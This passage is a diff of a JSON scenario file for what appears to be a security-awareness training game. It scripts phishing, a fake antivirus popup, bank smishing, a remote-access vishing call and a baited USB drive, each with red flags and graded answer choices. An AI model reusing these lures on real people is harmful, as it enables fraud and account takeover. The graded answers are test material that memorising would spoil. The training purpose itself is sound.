-      "slot": null,
-      "record": {
-        "id": "universal-search-ad-download-twin",
-        "isAttack": false,
-        "difficulty": "medium",
-        "title": "The PDF editor",
-        "debrief": "Real: the vendor's own address and a signed installer. Habit: install from the approved list, not from an ad, as you did.",
-        "family": "malvertising",
-        "familyLabel": "Legitimate look-alike",
-        "setting": "{{now.weekday}}, 10:03. A client's form won't open, and the team uses PaperLeaf.",
-        "message": "You search for a PDF editor your team uses and click the top result to download it.",
-        "beats": [
+          },
           {
-            "when": "10:03",
-            "host": "pc.browser",
-            "medium": "PC_BROWSER",
+            "when": "09:17",
+            "host": "pc.mail",
+            "medium": "PC_EMAIL",
             "trigger": "Computer",
-            "notification": "Browser — PaperLeaf PDF: free download",
+            "notification": "New attachment · LinkedIn Recruiter — Portfolio.pdf .exe",
+            "condition": "beat6 == a || beat6 == b",
             "artifact": {
-              "from": "",
+              "from": "Maya Rosen · LinkedIn Recruiter <maya.rosen@media-linkedin-cdn.com>",
               "replyTo": "",
-              "subject": "Search results",
-              "body": "Search: paperleaf pdf\n\nSponsored · PaperLeaf PDF: free download for Windows\nPaperLeaf, the PDF editor your team uses. Fast, free, safe.\n\npaperleaf.example.com · PaperLeaf: PDF editor\nDownload PaperLeaf for Windows and Mac.",
+              "subject": "Talent Partner, Northbridge Studio",
+              "body": "Hi, I saw your design work through a mutual contact. We are shortlisting contractors today and your portfolio looks like a strong fit. Could you take a quick look at the attached brief before 17:00?",
               "finePrint": "",
+              "attachment": "Portfolio.pdf        .exe",
+              "senderPhoneOrHandle": "",
+              "senderBadge": "",
+              "transcript": []
+            },
+            "npc": {
+              "name": "",
+              "jobTitle": "",
+              "appearance": "",
+              "dialogue": [],
+              "participants": []
+            },
+            "files": [
+              {
+                "name": "Portfolio.pdf        .exe",
+                "size": "2.4 MB",
+                "folder": "Downloads",
+                "kind": "Application"
+              }
+            ],
+            "supportingData": [
+              {
+                "key": "file.type",
+                "label": "Type",
+                "value": "Application"
+              },
+              {
+                "key": "file.source",
+                "label": "Downloaded from",
+                "value": "media-linkedin-cdn.com"
+              }
+            ],
+            "inspect": [
+              {
+                "field": "file.type"
+              },
+              {
+                "field": "file.source"
+              }
+            ],
+            "actions": [
+              {
+                "id": "files-open-0",
+                "control": "files.open",
+                "arg": "Portfolio.pdf        .exe",
+                "choiceKey": "a",
+                "label": "Open Portfolio",
+                "lines": []
+              },
+              {
+                "id": "files-report-1",
+                "control": "files.report",
+                "arg": "Portfolio.pdf        .exe",
+                "choiceKey": "b",
+                "label": "Report Attachment",
+                "lines": []
+              },
+              {
+                "id": "mail-forward-send-2",
+                "control": "mail.forward.send",
+                "arg": "",
+                "choiceKey": "b",
+                "label": "Send to IT Service Desk",
+                "lines": []
+              },
+              {
+                "id": "mail-reply-send-3",
+                "control": "mail.reply.send",
+                "arg": "",
+                "choiceKey": "c",
+                "label": "Thanks, received.",
+                "lines": []
+              },
+              {
+                "id": "mail-report-4",
+                "control": "mail.report",
+                "arg": "",
+                "choiceKey": "b",
+                "label": "Report",
+                "lines": []
+              },
+              {
+                "id": "mail-junk-5",
+                "control": "mail.junk",
+                "arg": "",
+                "choiceKey": "b",
+                "label": "Junk",
+                "lines": []
+              },
+              {
+                "id": "mail-block-6",
+                "control": "mail.block",
+                "arg": "",
+                "choiceKey": "b",
+                "label": "Block sender",
+                "lines": []
+              },
+              {
+                "id": "mail-delete-7",
+                "control": "mail.delete",
+                "arg": "",
+                "choiceKey": "c",
+                "label": "Delete",
+                "lines": []
+              }
+            ],
+            "choices": [
+              {
+                "key": "a",
+                "text": "Open Portfolio",
+                "reaction": ""
+              },
+              {
+                "key": "b",
+                "text": "Report Attachment / Send to IT Service Desk / Report / Junk / Block sender",
+                "reaction": ""
+              },
+              {
+                "key": "c",
+                "text": "Thanks, received. / Delete",
+                "reaction": ""
+              }
+            ]
+          },
+          {
+            "when": "09:19",
+            "host": "pc.popup",
+            "medium": "PC_POPUP",
+            "trigger": "Computer",
+            "notification": "Windows Security · Threat found: Trojan:Win32/Wacatac.B!ml — action required",
+            "condition": "beat7 == a || beat7 == b || beat7 == c",
+            "artifact": {
+              "from": "Windows Defender",
+              "replyTo": "",
+              "subject": "Windows Defender — Threat Detected",
+              "body": "Trojan:Win32/Wacatac.B!ml\n\nYour PC is infected with 3 threats that are stealing your data right now. Activate protection immediately to remove them.\n\nPremium Protection · $29.99 / year",
+              "finePrint": "The real Windows Security is free and built into Windows — it never takes payment. Close this and open the genuine app instead.",
               "attachment": "",
               "senderPhoneOrHandle": "",
               "senderBadge": "",
@@ -865,299 +775,90 @@
             },
             "supportingData": [
               {
-                "key": "page.url",
-                "label": "Page you're on",
-                "value": "https://paperleaf.example.com/download"
-              },
-              {
-                "key": "dl.file",
-                "label": "Download",
-                "value": "PaperLeaf_Setup.exe · 90 MB · signed: PaperLeaf Ltd"
-              },
-              {
-                "key": "verify.1",
-                "label": "Approved software list",
-                "value": "PaperLeaf: approved, install from paperleaf.example.com."
-              },
-              {
-                "key": "verify.2",
-                "label": "Service desk on internal chat",
-                "value": "Service desk: Yes, that's the vendor's site."
+                "key": "popup.payment",
+                "label": "Why is antivirus asking me to pay?",
+                "value": "The real Windows Security is free and built into Windows — it never takes payment."
               }
             ],
             "inspect": [
               {
-                "field": "page.url",
-                "find": "paperleaf.example.com",
-                "note": "The address on the approved list."
+                "field": "popup.payment"
               },
               {
-                "field": "dl.file",
-                "find": "signed",
-                "note": "Signed by the vendor."
-              }
-            ],
-            "records": [
-              {
-                "app": "work",
-                "table": "apps",
-                "id": "APP-PAPERLEAF",
-                "title": "PaperLeaf PDF editor",
-                "status": "Approved: install from paperleaf.example.com",
-                "fields": [],
-                "actions": [
-                  {
-                    "key": "install",
-                    "value": "Install from approved link"
-                  },
-                  {
-                    "key": "log",
-                    "value": "Log install"
-                  }
-                ]
-              }
-            ],
-            "contacts": [],
-            "page": {
-              "template": "portal",
-              "title": "PaperLeaf PDF: free download",
-              "url": "https://paperleaf.example.com/download",
-              "siteName": "PaperLeaf",
-              "primaryButton": "Download for Windows",
-              "fields": [
-                {
-                  "key": "actionId",
-                  "value": "download"
-                }
-              ]
-            },
-            "verify": [
-              {
-                "who": "it",
-                "says": "That's the real site. Go ahead."
+                "field": "finePrint"
               }
             ],
             "actions": [
               {
-                "id": "report",
-                "control": "browser.report",
-                "arg": "",
+                "id": "browser-submit-0",
+                "control": "browser.submit",
+                "arg": "pay",
                 "choiceKey": "a",
-                "label": "Report this download page",
+                "label": "Clean Now — $29.99/year",
                 "lines": []
               },
               {
-                "id": "install",
-                "control": "work.action",
-                "arg": "APP-PAPERLEAF.install",
-                "choiceKey": "b",
-                "label": "Install from the list",
-                "lines": []
-              },
-              {
-                "id": "tell",
-                "control": "chat.reply.send",
-                "arg": "thread:team-paperleaf",
-                "choiceKey": "b",
-                "label": "PaperLeaf's installed",
-                "lines": []
-              }
-            ],
-            "choices": [
-              {
-                "key": "a",
-                "text": "Report the page to the desk as an unsafe download.",
-                "reaction": ""
-              },
-              {
-                "key": "b",
-                "text": "Install it from the approved list; tell the team.",
-                "reaction": ""
-              }
-            ]
-          }
-        ]
-      }
-    },
-    {
-      "eventId": "universal-scan-popup-payment",
-      "slot": "A5",
-      "record": {
-        "id": "universal-scan-popup-payment",
-        "isAttack": true,
-        "difficulty": "low",
-        "title": "The scan nobody ran",
-        "debrief": "Tell: a browser window, not your company's protection, asked you to pay or call. Lever: fear of infection. Habit: check the real tray icon and log it with IT; never pay or call from a pop-up. Real case: the FTC warned in 2025 that fake security alerts lead to tech support scams.",
-        "family": "tech_support_scam",
-        "familyLabel": "Tech support and fake alerts",
-        "setting": "{{now.weekday}}, 10:10. You are halfway through a spreadsheet.",
-        "message": "A protection notice pops up about items on your PC.",
-        "beats": [
-          {
-            "when": "10:10",
-            "host": "pc.popup",
-            "medium": "PC_POPUP",
-            "trigger": "Computer",
-            "notification": "{{org.name}} Endpoint Protection — Scan complete: items found",
-            "artifact": {
-              "from": "Device Protection",
-              "replyTo": "",
-              "subject": "Your protection has expired",
-              "body": "A scan found 3 items on this PC:\n- browser-cache.dat\n- invoice_tmp.js\n- update.vbs\n\nYour subscription ended on {{now.date}}. Renew now for $89.99 to remove them, or call support on 555-0163.\n\n[Renew $89.99]",
-              "finePrint": "Device Protection Plus · support 555-0163",
-              "attachment": "",
-              "senderPhoneOrHandle": "555-0163",
-              "senderBadge": "",
-              "transcript": []
-            },
-            "npc": {
-              "name": "",
-              "jobTitle": "",
-              "appearance": "",
-              "dialogue": [],
-              "participants": []
-            },
-            "supportingData": [
-              {
-                "key": "popup.url",
-                "label": "Window address",
-                "value": "https://device-protect.example.net/scan"
-              },
-              {
-                "key": "verify.1",
-                "label": "{{org.name}} protection (tray icon)",
-                "value": "Last scan 07:30 today. No items found. Managed by {{org.name}} IT."
-              },
-              {
-                "key": "verify.2",
-                "label": "Service desk, 555-0100",
-                "value": "Company PCs don't use a paid protection subscription."
-              }
-            ],
-            "inspect": [
-              {
-                "field": "popup.url",
-                "find": "device-protect.example.net",
-                "note": "A web page, not the installed protection app."
-              },
-              {
-                "field": "finePrint",
-                "find": "555-0163",
-                "note": "Not a number in the company directory."
-              }
-            ],
-            "records": [
-              {
-                "app": "browser",
-                "table": "bookmarks",
-                "id": "it-tickets",
-                "title": "IT tickets",
-                "status": "Company",
-                "fields": [
-                  {
-                    "key": "url",
-                    "value": "https://support.{{org.domain}}/new"
-                  }
-                ]
-              }
-            ],
-            "contacts": [
-              {
-                "name": "Service Desk",
-                "number": "555-0100"
-              }
-            ],
-            "verify": [
-              {
-                "who": "it",
-                "says": "Your PC is clean. That window came from an ad on a web page; we've blocked it."
-              }
-            ],
-            "actions": [
-              {
-                "id": "close",
+                "id": "browser-tab-close-1",
                 "control": "browser.tab.close",
                 "arg": "",
-                "choiceKey": "a",
+                "choiceKey": "b",
                 "label": "Close",
                 "lines": []
               },
               {
-                "id": "report",
+                "id": "browser-report-2",
                 "control": "browser.report",
                 "arg": "",
-                "choiceKey": "a",
-                "label": "Report window",
-                "lines": []
-              },
-              {
-                "id": "renew",
-                "control": "browser.submit",
-                "arg": "renew",
                 "choiceKey": "b",
-                "label": "Renew $89.99",
+                "label": "Report",
                 "lines": []
-              },
-              {
-                "id": "call-number",
-                "control": "phone.dial",
-                "arg": "5550163",
-                "choiceKey": "c",
-                "label": "Call 555-0163",
-                "lines": [
-                  "Support: Thanks for calling. I can clean it remotely if you install our tool."
-                ]
               }
             ],
             "choices": [
               {
                 "key": "a",
-                "text": "Close the window and report it.",
+                "text": "Clean Now — $29.99/year",
                 "reaction": ""
               },
               {
                 "key": "b",
-                "text": "Renew with the company card to clean the PC.",
+                "text": "Close / Report",
                 "reaction": ""
-              },
-              {
-                "key": "c",
-                "text": "Call the support number on the screen to ask.",
-                "reaction": "Ringing…"
               }
             ]
           }
-        ]
+        ],
+        "gradeAllBeats": true
       }
     },
     {
-      "eventId": "finance-card-fraud-text",
+      "eventId": "l1main-bank-text",
       "slot": "B",
       "record": {
-        "id": "finance-card-fraud-text",
+        "id": "l1main-bank-text",
         "isAttack": true,
         "difficulty": "low",
-        "title": "The charge you didn't make",
-        "debrief": "Tell: the text asks you to call its own number; issuers say to use the back of your card. Lever: fear of a fraudulent charge. Habit: report the text and call the number on the card. Real case: fake fraud alerts about a big purchase were a top-3 text scam in FTC reports for 2024.",
-        "family": "callback_phishing",
-        "familyLabel": "Callback phishing",
-        "setting": "{{now.weekday}}, 10:20. Your personal phone buzzes on the desk.",
-        "message": "A card-fraud text about a large purchase.",
+        "title": "Bank text message",
+        "family": "smishing",
+        "familyLabel": "Text message phishing",
+        "debrief": "The link led to a credential-harvesting site: bit.ly/nb-case-4831 expanded to national-bank-secure.com, not the bank’s real site (nationalbank.com). A shortcode sender can be spoofed. Call the number on the back of your card.",
+        "setting": "Your personal phone buzzed. A text from shortcode 7726 claims to be National Bank, warns about a blocked payment, and pushes you to verify through a shortened link.",
+        "message": "You received a text from a bank shortcode. Does anything seem off?",
         "beats": [
           {
-            "when": "10:20",
+            "when": "09:21",
             "host": "mobile.sms",
             "medium": "SMS",
             "trigger": "Phone",
-            "notification": "555-0118 — {{org.name}} Corporate Card: Did you make a $2,480.00 purchase?",
+            "notification": "7726 NATBANK — FRAUD ALERT: Unusual transaction detected...",
             "artifact": {
-              "from": "555-0118",
+              "from": "7726 NATBANK",
               "replyTo": "",
               "subject": "",
-              "body": "{{org.name}} Corporate Card: Did you make a $2,480.00 purchase at HALL & HEARTH VENUES with card ending 8820? Reply YES or NO. If not, call our fraud team now: 555-0164.",
-              "finePrint": "",
+              "body": "National Bank: A card payment of $2,847.00 was attempted from your account.\n\nIf this wasn't you, verify immediately to freeze the transfer:\nbit.ly/nb-case-4831\n\nReply STOP to opt out of security alerts.",
+              "finePrint": "Link preview: bit.ly/nb-case-4831 expands to national-bank-secure.com",
               "attachment": "",
-              "senderPhoneOrHandle": "555-0118",
+              "senderPhoneOrHandle": "7726",
               "senderBadge": "",
               "transcript": []
             },
@@ -1170,146 +871,250 @@
             },
             "supportingData": [
               {
-                "key": "verify.1",
-                "label": "Expense app",
-                "value": "No purchase at Hall & Hearth Venues. Last card use: Friday."
-              },
-              {
-                "key": "verify.2",
-                "label": "Card issuer, number on the back of your card",
-                "value": "No alerts sent today. Card ending 8820 is fine."
+                "key": "link.verify",
+                "label": "Link",
+                "value": "bit.ly/nb-case-4831 → national-bank-secure.com"
               }
             ],
             "inspect": [
               {
-                "field": "body",
-                "find": "555-0164",
-                "note": "A number in the text, not the one on the back of the card."
-              }
-            ],
-            "records": [
-              {
-                "app": "work",
-                "table": "cards",
-                "id": "card-8820",
-                "title": "Corporate card ending 8820",
-                "status": "Active",
-                "fields": [],
-                "actions": [
-                  {
-                    "key": "freeze",
-                    "value": "Freeze card"
-                  }
-                ]
-              },
-              {
-                "app": "work",
-                "table": "expenses",
-                "id": "exp-app",
-                "title": "My expenses",
-                "status": "Open",
-                "fields": [
-                  {
-                    "key": "recent",
-                    "value": "No purchase at Hall & Hearth Venues"
-                  }
-                ]
+                "field": "link.verify",
+                "find": "national-bank-secure.com",
+                "note": "Not nationalbank.com — suspicious lookalike domain"
               }
             ],
             "contacts": [
               {
-                "name": "Card issuer (back of card)",
-                "number": "555-0118"
-              }
-            ],
-            "verify": [
-              {
-                "who": "finance",
-                "says": "That charge isn't on the card. Report the text."
+                "name": "National Bank (number on your card)",
+                "number": "555-0188"
               }
             ],
             "actions": [
               {
-                "id": "dial",
-                "control": "phone.dial",
-                "arg": "5550164",
+                "id": "sms-link-tap-0",
+                "control": "sms.link.tap",
+                "arg": "verify",
                 "choiceKey": "a",
-                "label": "Call 555-0164",
-                "lines": [
-                  "Agent: Fraud team. I'll need the code we just sent to verify you."
-                ]
-              },
-              {
-                "id": "report",
-                "control": "sms.report",
-                "arg": "",
-                "choiceKey": "b",
-                "label": "Report text",
+                "label": "Tap the link",
                 "lines": []
               },
               {
-                "id": "block",
+                "id": "sms-reply-send-1",
+                "control": "sms.reply.send",
+                "arg": "details",
+                "choiceKey": "a",
+                "label": "Reply with account details",
+                "lines": []
+              },
+              {
+                "id": "phone-dial-2",
+                "control": "phone.dial",
+                "arg": "555-0188",
+                "choiceKey": "b",
+                "label": "Call bank using official number",
+                "lines": []
+              },
+              {
+                "id": "sms-report-3",
+                "control": "sms.report",
+                "arg": "",
+                "choiceKey": "b",
+                "label": "Report as phishing",
+                "lines": []
+              },
+              {
+                "id": "sms-block-4",
                 "control": "sms.block",
                 "arg": "",
                 "choiceKey": "b",
                 "label": "Block number",
                 "lines": []
+              }
+            ],
+            "choices": [
+              {
+                "key": "a",
+                "text": "Tap the link / Reply with account details",
+                "reaction": ""
               },
               {
-                "id": "reply-no",
-                "control": "sms.reply.send",
-                "arg": "NO",
-                "choiceKey": "c",
-                "label": "NO",
+                "key": "b",
+                "text": "Call bank using official number / Report as phishing / Block number",
+                "reaction": ""
+              }
+            ]
+          }
+        ],
+        "gradeAllBeats": false
+      }
+    },
+    {
+      "eventId": "l1main-helpdesk-call",
+      "slot": "C",
+      "record": {
+        "id": "l1main-helpdesk-call",
+        "isAttack": true,
+        "difficulty": "medium",
+        "title": "Call from “IT helpdesk”",
+        "family": "remote_access_vishing",
+        "familyLabel": "Remote access by phone",
+        "debrief": "Reading out the code would give the caller Remote Desktop access to your PC. Red flags: unexpected call asking for remote access, pressure to act fast, requesting you to run commands, and telling you not to call back officially. Always hang up and call IT back on a number you look up.",
+        "setting": "The office landline is ringing. The display shows: IT Helpdesk — Internal Ext 4471. A calm voice says your machine is infected, needs remote access right now, and warns you not to hang up or call the official help desk queue.",
+        "message": "Phone call incoming. The caller ID says IT Helpdesk, but the caller wants remote access and tells you not to call back through official channels.",
+        "beats": [
+          {
+            "when": "09:28",
+            "host": "deskPhone",
+            "medium": "PHONE_CALL",
+            "trigger": "Phone",
+            "notification": "INCOMING CALL · IT HELPDESK — EXT 4471",
+            "artifact": {
+              "from": "IT HELPDESK — EXT 4471",
+              "replyTo": "",
+              "subject": "",
+              "body": "",
+              "finePrint": "",
+              "attachment": "",
+              "senderPhoneOrHandle": "Internal Extension",
+              "senderBadge": "",
+              "transcript": []
+            },
+            "npc": {
+              "name": "James",
+              "jobTitle": "IT support (as introduced)",
+              "appearance": "",
+              "dialogue": [],
+              "participants": []
+            },
+            "supportingData": [
+              {
+                "key": "caller",
+                "label": "Caller ID",
+                "value": "IT HELPDESK — EXT 4471 · Spoofed caller ID: internal labels can be faked"
+              }
+            ],
+            "inspect": [
+              {
+                "field": "caller"
+              }
+            ],
+            "dialogue": {
+              "start": "j1",
+              "nodes": [
+                {
+                  "id": "j1",
+                  "speaker": "James",
+                  "text": "Hi, this is James from IT support. Am I speaking with you today?",
+                  "replies": [
+                    {
+                      "text": "Yes",
+                      "next": "j2"
+                    },
+                    {
+                      "text": "Who is this?",
+                      "next": "j2"
+                    }
+                  ]
+                },
+                {
+                  "id": "j2",
+                  "speaker": "James",
+                  "text": "We've detected your workstation is generating unusual network traffic — looks like a possible malware infection. I need to run a remote diagnostic.",
+                  "replies": [
+                    {
+                      "text": "",
+                      "next": "j3"
+                    }
+                  ]
+                },
+                {
+                  "id": "j3",
+                  "speaker": "James",
+                  "text": "I just need you to press Windows+R, type 'mstsc', then read me the 9-digit code that appears. This gives our system secure read-only access.",
+                  "replies": [
+                    {
+                      "text": "",
+                      "next": "j4"
+                    }
+                  ]
+                },
+                {
+                  "id": "j4",
+                  "speaker": "James",
+                  "text": "It's completely standard procedure. Do not call back through the help desk queue — they'll just route you back to me and we'll lose the containment window. I can see ticket IT-2024-9981 if you want to verify.",
+                  "replies": [
+                    {
+                      "text": "Read Out The Code",
+                      "action": "assist-allow-0"
+                    },
+                    {
+                      "text": "Hang Up & Report to IT",
+                      "action": "phone-hangup-1"
+                    }
+                  ]
+                }
+              ]
+            },
+            "actions": [
+              {
+                "id": "assist-allow-0",
+                "control": "assist.allow",
+                "arg": "mstsc",
+                "choiceKey": "a",
+                "label": "Read Out The Code",
+                "lines": []
+              },
+              {
+                "id": "phone-hangup-1",
+                "control": "phone.hangup",
+                "arg": "",
+                "choiceKey": "b",
+                "label": "Hang Up & Report to IT",
                 "lines": []
               }
             ],
             "choices": [
               {
                 "key": "a",
-                "text": "Call the fraud team number in the text.",
+                "text": "Read Out The Code",
                 "reaction": ""
               },
               {
                 "key": "b",
-                "text": "Report the text and block the number.",
+                "text": "Hang Up & Report to IT",
                 "reaction": ""
-              },
-              {
-                "key": "c",
-                "text": "Reply NO to say the purchase wasn't mine.",
-                "reaction": "Sent."
               }
             ]
           }
-        ]
+        ],
+        "gradeAllBeats": false
       }
     },
     {
-      "eventId": "universal-found-usb-lift",
+      "eventId": "l1main-usb-washroom",
       "slot": "D",
       "record": {
-        "id": "universal-found-usb-lift",
+        "id": "l1main-usb-washroom",
         "isAttack": true,
-        "difficulty": "low",
-        "title": "Salary review, found by the lift",
-        "debrief": "Tell: an unknown drive with a label made to tempt you. Lever: curiosity. Habit: found drives go to IT unopened, never into any PC. Real case: in a 2016 campus study, people opened files on 45% of 297 dropped USB drives (Tischer et al.).",
+        "difficulty": "medium",
+        "title": "USB stick found in the office",
         "family": "removable_media",
         "familyLabel": "Removable media",
-        "setting": "{{now.weekday}}, 10:30. You walk to the washrooms by the lift.",
-        "message": "A USB drive lies on the floor by the washrooms.",
+        "debrief": "Opening a file from an unknown USB can launch macros, shortcuts or firmware payloads before you see anything. Attackers label these drives to make you curious (“salary”, “payroll”). Rule: never plug in a USB you didn't buy yourself; reporting means IT can check if other drives were planted around the building.",
+        "setting": "On your way back from the bathroom you spotted a USB stick on the counter with a printed label: 'HR_PAYROLL_Q4 — CONFIDENTIAL'. Nobody is around. You pick it up.",
+        "message": "You found a USB stick in the washroom labelled 'Salary 2025'. Curiosity is the vulnerability.",
         "beats": [
           {
-            "when": "10:30",
+            "when": "09:34",
             "host": "usb",
             "medium": "USB",
             "trigger": "Usb",
-            "notification": "You find a USB drive by the lift washrooms",
+            "notification": "UNKNOWN DEVICE FOUND",
             "artifact": {
               "from": "",
               "replyTo": "",
-              "subject": "USB drive",
-              "body": "A grey USB drive lies on the floor by the washrooms near the lift. A printed label reads: Salary review {{now.fiscal_quarter}} – Confidential.",
+              "subject": "UNKNOWN DEVICE FOUND",
+              "body": "On your way back from the bathroom you spotted a USB stick on the counter with a printed label: 'HR_PAYROLL_Q4 — CONFIDENTIAL'. Nobody is around. You pick it up.",
               "finePrint": "",
               "attachment": "",
               "senderPhoneOrHandle": "",
@@ -1327,1310 +1132,57 @@
               {
                 "key": "label.text",
                 "label": "Label",
-                "value": "Salary review {{now.fiscal_quarter}} – Confidential"
-              },
-              {
-                "key": "verify.1",
-                "label": "Lost property log (reception)",
-                "value": "No USB drive reported lost today."
-              },
-              {
-                "key": "verify.2",
-                "label": "Service desk, 555-0100",
-                "value": "Found drives come to us unopened; we check them on a separate machine."
+                "value": "HR_PAYROLL_Q4 — CONFIDENTIAL"
               }
             ],
             "inspect": [
               {
-                "field": "label.text",
-                "find": "Confidential",
-                "note": "No owner's name, only a label that invites a look."
-              }
-            ],
-            "records": [],
-            "contacts": [
-              {
-                "name": "Service Desk",
-                "number": "555-0100"
-              },
-              {
-                "name": "Reception",
-                "number": "555-0110"
-              }
-            ],
-            "files": [
-              {
-                "name": "Salary review",
-                "size": "32 GB",
-                "folder": "/",
-                "kind": "removable media"
-              }
-            ],
-            "verify": [
-              {
-                "who": "it",
-                "says": "Thanks for bringing it straight here. We'll check it away from the network."
+                "field": "label.text"
               }
             ],
             "actions": [
               {
-                "id": "plug-mine",
+                "id": "world-plug-in-0",
                 "control": "world.plug.in",
                 "arg": "my-pc",
                 "choiceKey": "a",
-                "label": "Plug into my PC",
+                "label": "Plug It In",
                 "lines": []
               },
               {
-                "id": "plug-spare",
-                "control": "world.plug.in",
-                "arg": "spare-pc",
-                "choiceKey": "b",
-                "label": "Try the spare PC",
-                "lines": []
-              },
-              {
-                "id": "take-it",
+                "id": "world-takeTo-it-1",
                 "control": "world.takeTo.it",
                 "arg": "",
-                "choiceKey": "c",
-                "label": "Take to IT",
-                "lines": []
-              },
-              {
-                "id": "hand-it",
-                "control": "world.hand.over",
-                "arg": "it",
-                "choiceKey": "c",
-                "label": "Hand it over",
+                "choiceKey": "b",
+                "label": "Leave It & Report",
                 "lines": []
               }
             ],
             "choices": [
               {
                 "key": "a",
-                "text": "Plug it into my PC to find the owner.",
+                "text": "Plug It In",
                 "reaction": ""
               },
               {
                 "key": "b",
-                "text": "Plug it into the spare PC in the printer bay first.",
+                "text": "Leave It & Report",
                 "reaction": ""
-              },
-              {
-                "key": "c",
-                "text": "Take it to IT unopened and hand it over.",
-                "reaction": ""
-              }
-            ]
-          }
-        ]
-      }
-    },
-    {
-      "eventId": "finance-duplicate-invoice-twin",
-      "slot": null,
-      "record": {
-        "id": "finance-duplicate-invoice-twin",
-        "isAttack": false,
-        "difficulty": "low",
-        "title": "The reminder for an invoice you've paid",
-        "debrief": "Real: the ledger shows CS-2317 approved and unpaid, matching Crestline's statement. Habit: check the ledger, then pay, as you did.",
-        "family": "fake_invoice",
-        "familyLabel": "Legitimate look-alike",
-        "setting": "{{now.weekday}}, 10:40. You're working through AP.",
-        "message": "A supplier reminds you that an invoice is overdue.",
-        "beats": [
-          {
-            "when": "10:40",
-            "host": "pc.mail",
-            "medium": "PC_EMAIL",
-            "trigger": "Computer",
-            "notification": "Crestline Office Systems — Payment reminder: CS-2317",
-            "artifact": {
-              "from": "Crestline Office Systems",
-              "replyTo": "",
-              "subject": "Payment reminder: CS-2317",
-              "body": "Hello,\n\nOur records show invoice CS-2317 for October equipment maintenance, $8,450.00, is still outstanding. Please arrange payment this week to avoid late charges under the service agreement.\n\nAccounts receivable\nCrestline Office Systems",
-              "finePrint": "",
-              "attachment": "CS-2317.pdf",
-              "senderPhoneOrHandle": "",
-              "senderBadge": "",
-              "transcript": []
-            },
-            "npc": {
-              "name": "",
-              "jobTitle": "",
-              "appearance": "",
-              "dialogue": [],
-              "participants": []
-            },
-            "supportingData": [
-              {
-                "key": "sender.address",
-                "label": "Sender address",
-                "value": "ar@crestline.example.com"
-              },
-              {
-                "key": "ap.status",
-                "label": "AP ledger: CS-2317",
-                "value": "Approved, unpaid · not yet"
-              },
-              {
-                "key": "verify.1",
-                "label": "Crestline statement (supplier portal)",
-                "value": "Statement shows CS-2317 due on the 1st, unpaid."
-              },
-              {
-                "key": "verify.2",
-                "label": "Crestline, 555-0127 from the vendor master (you dial)",
-                "value": "Crestline: Yes, CS-2317 is a few days late; pay this week and there's no charge."
-              }
-            ],
-            "inspect": [
-              {
-                "field": "ap.status",
-                "find": "unpaid",
-                "note": "Approved and not yet paid."
-              }
-            ],
-            "records": [
-              {
-                "app": "work",
-                "table": "invoices",
-                "id": "CS-2317",
-                "title": "Crestline Office Systems · $8,450.00",
-                "status": "Approved, unpaid",
-                "fields": [
-                  {
-                    "key": "paid",
-                    "value": "not yet"
-                  }
-                ],
-                "actions": [
-                  {
-                    "key": "pay",
-                    "value": "Pay now"
-                  },
-                  {
-                    "key": "flagDuplicate",
-                    "value": "Flag as duplicate"
-                  }
-                ]
-              }
-            ],
-            "contacts": [
-              {
-                "name": "Crestline (vendor master)",
-                "number": "555-0127"
-              }
-            ],
-            "verify": [
-              {
-                "who": "finance",
-                "says": "It's due. Pay it."
-              }
-            ],
-            "actions": [
-              {
-                "id": "pay",
-                "control": "work.action",
-                "arg": "CS-2317.pay",
-                "choiceKey": "a",
-                "label": "Pay now",
-                "lines": []
-              },
-              {
-                "id": "paid",
-                "control": "mail.reply.send",
-                "arg": "paid",
-                "choiceKey": "a",
-                "label": "Paid.",
-                "lines": []
-              },
-              {
-                "id": "report",
-                "control": "mail.report",
-                "arg": "",
-                "choiceKey": "b",
-                "label": "Report",
-                "lines": []
-              },
-              {
-                "id": "block",
-                "control": "mail.block",
-                "arg": "",
-                "choiceKey": "b",
-                "label": "Block sender",
-                "lines": []
-              }
-            ],
-            "choices": [
-              {
-                "key": "a",
-                "text": "Pay CS-2317 and reply that it's paid.",
-                "reaction": ""
-              },
-              {
-                "key": "b",
-                "text": "Report the email and block the sender.",
-                "reaction": ""
-              }
-            ]
-          }
-        ]
-      }
-    },
-    {
-      "eventId": "universal-unpaid-toll-text-twin",
-      "slot": null,
-      "record": {
-        "id": "universal-unpaid-toll-text-twin",
-        "isAttack": false,
-        "difficulty": "low",
-        "title": "The unpaid toll",
-        "debrief": "Real: the agency's own site and an unpaid toll in the Fleet app. Habit: pay from the Fleet app, as you did.",
-        "family": "smishing",
-        "familyLabel": "Legitimate look-alike",
-        "setting": "{{now.weekday}}, 10:50. You drove pool car 07 to a client yesterday.",
-        "message": "A text says the pool car you drove has an unpaid toll.",
-        "beats": [
-          {
-            "when": "10:50",
-            "host": "mobile.sms",
-            "medium": "SMS",
-            "trigger": "Phone",
-            "notification": "{{org.office_city}} Tolls — unpaid toll",
-            "artifact": {
-              "from": "{{org.office_city}} Tolls",
-              "replyTo": "",
-              "subject": "",
-              "body": "{{org.office_city}} Tolls: Pool car plate ending 4K7 has an unpaid toll of $6.85. Pay today to avoid a $50 late fee: https://citytolls.example.org/pay",
-              "finePrint": "",
-              "attachment": "",
-              "senderPhoneOrHandle": "{{org.office_city}} Tolls",
-              "senderBadge": "",
-              "transcript": []
-            },
-            "npc": {
-              "name": "",
-              "jobTitle": "",
-              "appearance": "",
-              "dialogue": [],
-              "participants": []
-            },
-            "supportingData": [
-              {
-                "key": "sms.link",
-                "label": "Link in the text",
-                "value": "https://citytolls.example.org/pay"
-              },
-              {
-                "key": "verify.1",
-                "label": "Fleet app: pool car 07",
-                "value": "POOL-07: one toll unpaid (card declined), yesterday 17:42. Toll alerts go to the booking driver."
-              },
-              {
-                "key": "verify.2",
-                "label": "Fleet desk on internal chat",
-                "value": "Fleet desk: Yes, the card failed. Pay it in the app."
-              }
-            ],
-            "inspect": [
-              {
-                "field": "sms.link",
-                "find": "citytolls.example.org",
-                "note": "The toll agency's own site."
-              }
-            ],
-            "records": [
-              {
-                "app": "work",
-                "table": "fleet",
-                "id": "POOL-07",
-                "title": "Pool car 07 (plate …4K7)",
-                "status": "Toll unpaid: card declined",
-                "fields": [],
-                "actions": [
-                  {
-                    "key": "payToll",
-                    "value": "Pay toll from fleet account"
-                  }
-                ]
-              }
-            ],
-            "contacts": [],
-            "verify": [
-              {
-                "who": "finance",
-                "says": "That's real. Pay it in the Fleet app."
-              }
-            ],
-            "actions": [
-              {
-                "id": "paytoll",
-                "control": "work.action",
-                "arg": "POOL-07.payToll",
-                "choiceKey": "a",
-                "label": "Pay in Fleet app",
-                "lines": []
-              },
-              {
